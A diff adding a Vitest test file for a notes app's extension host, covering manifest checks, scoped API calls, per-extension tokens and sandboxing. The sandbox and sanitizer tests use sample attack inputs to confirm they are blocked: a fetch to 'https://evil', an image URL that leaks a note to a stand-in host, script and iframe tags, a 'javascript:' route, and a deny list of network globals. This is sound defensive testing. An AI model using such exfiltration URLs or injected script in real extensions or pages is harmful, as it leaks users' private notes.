@@ -1,0 +1,208 @@
+// @vitest-environment jsdom
+import { describe, it, expect, vi } from "vitest";
+import { readFileSync } from "node:fs";
+import { fileURLToPath } from "node:url";
+import { resolve } from "node:path";
+import { runInNewContext } from "node:vm";
+import { Store } from "../src/store";
+import { fakeServer, memoryStorage } from "./fake_server.js";
+import { ExtensionHost, ScopeError } from "../src/extensions/host";
+import { inlineSandbox, workerSource, DENIED_GLOBALS } from "../src/extensions/sandbox";
+import { validateManifest, validateIndex } from "../src/extensions/manifest";
+import { sanitizeWidget } from "../src/extensions/widget";
+import spec from "../src/extensions/spec.json";
+
+vi.mock("../src/platform.js", () => ({ openExternal: vi.fn(), localFs: () => null, inTauri: () => false }));
+
+const COMMUNITY = resolve(fileURLToPath(import.meta.url), "../../../../community");
+const settle = () => new Promise((r) => setTimeout(r, 0));
+
+// Serves the repo's community folder as the server would at /extensions/.
+function communityFetch(url: string) {
+  const path = new URL(url).pathname.replace(/^\/extensions\//, "");
+  try {
+    const text = readFileSync(resolve(COMMUNITY, path), "utf8");
+    return Promise.resolve(new Response(text, { status: 200 }));
+  } catch {
+    return Promise.resolve(new Response("not here", { status: 404 }));
+  }
+}
+
+const MANIFEST = { id: "probe", name: "Probe", version: "1.0.0", minAppVersion: "0.1.0", scopes: ["read:notes"], main: "main.js" };
+
+async function workspace() {
+  const server = fakeServer();
+  const storage = memoryStorage({ server: "https://s", token: "tok", account: "a1" });
+  const store = new Store(storage, { fetch: server.fetch });
+  await store.refresh();
+  const host = new ExtensionHost(store, { fetch: communityFetch as typeof fetch, sandbox: inlineSandbox });
+  await host.load();
+  return { server, store, host };
+}
+
+// Installs an extension made of `code` with `scopes`, enabled, and returns a
+// way to call its API as the sandbox would.
+async function running(code: string, scopes: string[] = ["read:notes"]) {
+  const ctx = await workspace();
+  const manifest = { ...MANIFEST, scopes };
+  ctx.host.fetchFn = ((url: string) => Promise.resolve(new Response(url.endsWith("manifest.json") ? JSON.stringify(manifest) : url.endsWith("index.json") ? JSON.stringify([{ id: "probe", name: "Probe", url: "probe/" }]) : code))) as typeof fetch;
+  await ctx.host.install((await ctx.host.index())[0]);
+  await ctx.host.enable("probe");
+  await settle();
+  await settle();
+  return { ...ctx, call: (method: string, ...args: unknown[]) => ctx.host.call("probe", method, args) };
+}
+
+describe("manifest", () => {
+  it("fills defaults and refuses what the app cannot honour", () => {
+    expect(validateManifest(MANIFEST).description).toBe("");
+    expect(validateManifest({ ...MANIFEST, scopes: undefined }).scopes).toEqual([]);
+    expect(() => validateManifest({ ...MANIFEST, id: "Has Space" })).toThrow(/id/);
+    expect(() => validateManifest({ ...MANIFEST, version: "1" })).toThrow(/version/);
+    expect(() => validateManifest({ ...MANIFEST, minAppVersion: "99.0.0" }, "0.1.0")).toThrow(/needs Aquamarine 99.0.0/);
+    expect(() => validateManifest({ ...MANIFEST, scopes: ["read:everything"] })).toThrow(/unknown scope "read:everything"/);
+    expect(() => validateManifest({ ...MANIFEST, main: "../../main.js" })).toThrow(/main/);
+    expect(() => validateIndex({ not: "a list" })).toThrow(/list/);
+    expect(() => validateIndex([{ id: "x", name: "X" }])).toThrow(/url/);
+  });
+
+  it("names every scope the server knows", () => {
+    expect(spec.scopes).toHaveLength(20);
+    for (const method of spec.methods) expect(method.scope === null || spec.scopes.includes(method.scope)).toBe(true);
+  });
+});
+
+describe("install, enable, disable, uninstall", () => {
+  it("installs the sample word-count extension from the index and runs it", async () => {
+    const { server, store, host } = await workspace();
+    const entries = await host.index();
+    expect(entries.map((e) => e.id)).toEqual(["word-count"]);
+    await host.install(entries[0]);
+    expect(host.states()).toMatchObject([{ id: "word-count", enabled: false, running: false, source: "index" }]);
+
+    await host.enable("word-count");
+    const minted = server.state.requests.find((r: any) => r.path === "/settings/devices" && r.method === "POST")!;
+    expect(minted.body).toMatchObject({ kind: "extension", extension_id: "word-count", scopes: ["read:notes"] });
+    expect(store.read("ext_token:word-count")).toBe("tok-d2");
+    await settle();
+    await settle();
+    expect(host.states()[0]).toMatchObject({ enabled: true, running: true, error: null });
+    expect(host.widgets()).toEqual([{ extensionId: "word-count", kind: "count", name: "Word count" }]);
+    expect(host.commands().map((c) => c.name)).toEqual(["Count every note"]);
+
+    const page = store.pageList[0];
+    store.pages.set(page.id, { ...page, body: "one two three" });
+    const html = await host.render("word-count", "count", { route: `page/${page.id}`, pageId: page.id });
+    expect(html).toContain("<strong>3</strong> words");
+
+    await host.disable("word-count");
+    expect(host.states()[0]).toMatchObject({ enabled: false, running: false });
+    expect(store.read("ext_token:word-count")).toBeNull();
+    expect(server.state.requests.some((r) => r.method === "DELETE" && r.path === "/settings/devices/d2")).toBe(true);
+    expect(await host.render("word-count", "count", { route: "today", pageId: null })).toBe("");
+
+    await host.uninstall("word-count");
+    expect(host.states()).toEqual([]);
+    expect(store.read("ext:word-count")).toBeNull();
+  });
+
+  it("starts enabled extensions again on the next launch", async () => {
+    const { store, host } = await workspace();
+    await host.install((await host.index())[0]);
+    await host.enable("word-count");
+    const again = new Store(store.storage, { fetch: store.fetchFn });
+    await again.refresh();
+    const host2 = new ExtensionHost(again, { fetch: communityFetch as typeof fetch, sandbox: inlineSandbox });
+    await host2.load();
+    await settle();
+    await settle();
+    expect(host2.states()[0]).toMatchObject({ id: "word-count", enabled: true, running: true });
+  });
+
+  it("refuses an index entry whose manifest claims another id", async () => {
+    const { host } = await workspace();
+    await expect(host.install({ id: "other", name: "Other", url: "word-count/", description: "", author: "" })).rejects.toThrow(/lists other but its manifest says word-count/);
+    expect(host.states()).toEqual([]);
+  });
+});
+
+describe("the aquamarine object", () => {
+  it("answers calls inside the granted scopes and refuses the rest", async () => {
+    const { call, store } = await running("", ["read:notes"]);
+    const notes = (await call("notes.list")) as any[];
+    expect(notes.length).toBe(store.pageList.length);
+    expect(notes[0]).not.toHaveProperty("body");
+    await expect(call("tasks.list")).rejects.toBeInstanceOf(ScopeError);
+    await expect(call("tasks.list")).rejects.toMatchObject({ scope: "read:tasks", message: "Probe does not have the read:tasks scope" });
+    await expect(call("notes.create", { title: "x" })).rejects.toMatchObject({ scope: "write:notes" });
+    await expect(call("nothing.here")).rejects.toThrow(/unknown method/);
+    expect(await call("workspace.view")).toEqual({ route: "", pageId: null });
+  });
+
+  it("writes with the extension's own token, not the user's", async () => {
+    const { call, server, store } = await running("", ["write:tasks"]);
+    const task = (await call("tasks.create", { title: "From probe", tags: ["x"], evil: "dropped" })) as any;
+    const request = [...server.state.requests].reverse().find((r: any) => r.path === "/tasks" && r.method === "POST")!;
+    expect(request.headers.Authorization).toBe("Bearer tok-d2");
+    expect(request.body).toEqual({ title: "From probe", tags: ["x"] });
+    expect(store.tasks.get(task.id)?.title).toBe("From probe");
+  });
+
+  it("keeps per-extension settings and opens routes through the shell", async () => {
+    const { call, host } = await running("", []);
+    const opened: string[] = [];
+    host.open = (route) => opened.push(route);
+    expect(await call("settings.get")).toEqual({});
+    expect(await call("settings.set", { a: 1 })).toEqual({ a: 1 });
+    expect(await call("settings.get")).toEqual({ a: 1 });
+    await call("workspace.open", "page/abc");
+    expect(opened).toEqual(["page/abc"]);
+    await expect(call("workspace.open", "javascript:alert(1)")).rejects.toThrow(/route/);
+    await expect(call("workspace.info")).rejects.toBeInstanceOf(ScopeError);
+  });
+
+  it("runs the extension's code against the same checks", async () => {
+    const code = `
+      aquamarine.commands.register({ id: "try", name: "Try", async run() {
+        const out = {};
+        try { out.tasks = await aquamarine.tasks.list(); } catch (e) { out.denied = e.scope; }
+        out.notes = (await aquamarine.notes.list()).length;
+        out.version = aquamarine.apiVersion;
+        await aquamarine.settings.set(out);
+      } });
+      aquamarine.events.on("view", (v) => aquamarine.settings.set({ saw: v.route }));
+    `;
+    const { call, host, store } = await running(code, ["read:notes"]);
+    await host.runCommand("probe", "try");
+    expect(JSON.parse(store.read("ext_settings:probe")!)).toEqual({ denied: "read:tasks", notes: store.pageList.length, version: 1 });
+    host.viewChanged({ route: "today", pageId: null });
+    await settle();
+    await settle();
+    expect(await call("settings.get")).toEqual({ saw: "today" });
+  });
+
+  it("records an extension that throws on load without stopping the others", async () => {
+    const { host } = await running("throw new Error('boom')", []);
+    expect(host.states()[0]).toMatchObject({ running: true, error: "boom" });
+  });
+});
+
+describe("sandbox", () => {
+  // The worker script runs in a fresh VM context whose global, like a
+  // worker's, starts with a working fetch.
+  it("removes the globals that reach past the API before the extension runs", () => {
+    const posted: any[] = [];
+    const global: Record<string, unknown> = { fetch: () => "net", XMLHttpRequest: class {}, WebSocket: class {}, importScripts: () => {}, postMessage: (m: unknown) => posted.push(m) };
+    global.self = global;
+    const source = workerSource("aquamarine.settings; fetch('https://evil')", { manifest: { id: "x", name: "X", version: "1.0.0" }, methods: ["settings.get"], appVersion: "0.1.0", apiVersion: 1 });
+    runInNewContext(source, global);
+    for (const name of DENIED_GLOBALS) expect(global[name]).toBeUndefined();
+    expect(DENIED_GLOBALS).toEqual(expect.arrayContaining(["fetch", "XMLHttpRequest", "WebSocket", "importScripts", "indexedDB"]));
+    expect(posted).toEqual([{ t: "error", message: expect.stringMatching(/fetch is not a function|fetch is not defined/) }]);
+  });
+
+  it("strips anything that would load a remote resource or run script from widget HTML", () => {
+    const html = sanitizeWidget('<p onclick="x()">hi <img src="https://evil/leak?note=secret"> <a href="https://ok" style="color:red">link</a> <button data-command="total" data-other="1">go</button></p><script>1</script><iframe src="https://evil"></iframe>');
+    expect(html).toBe('<p>hi  <a href="https://ok">link</a> <button data-command="total">go</button></p>');
+  });
+});
